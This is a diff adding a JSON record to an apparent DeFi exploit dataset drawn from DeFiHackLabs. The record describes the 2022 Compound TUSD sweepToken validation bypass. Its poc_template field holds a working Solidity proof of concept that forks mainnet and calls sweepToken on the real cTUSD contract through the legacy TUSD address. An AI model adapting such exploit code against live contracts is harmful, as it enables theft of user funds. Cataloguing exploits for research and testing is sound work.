@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20220322_compoundtusdsweeptokenbypass",
+  "slug": "compoundtusdswe_insufficientval",
+  "vuln_type": "Insufficient validation",
+  "protocol_name": "CompoundTUSDSweepTokenBypass",
+  "attack_date": "2022-03-22",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "CompoundTUSDSweepTokenBypass - Insufficient validation",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    ICErc20Delegate cTUSD = ICErc20Delegate(0x12392F67bdf24faE0AF363c24aC620a2f67DAd86);\n    IERC20 tusd = IERC20(0x0000000000085d4780B73119b644AE5ecd22b376);\n    address tusdLegacy = 0x8dd5fbCe2F6a956C3022bA3663759011Dd51e73E;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 14_266_479); // fork mainnet at block 14266479\n    }\n\n    function testExample() public {\n        emit log_named_uint(\"Before exploit, Compound TUSD balance:\", tusd.balanceOf(address(cTUSD)));\n        cTUSD.sweepToken(tusdLegacy);\n        emit log_named_uint(\"After exploit, Compound TUSD balance:\", tusd.balanceOf(address(cTUSD)));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-03/CompoundTusd_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
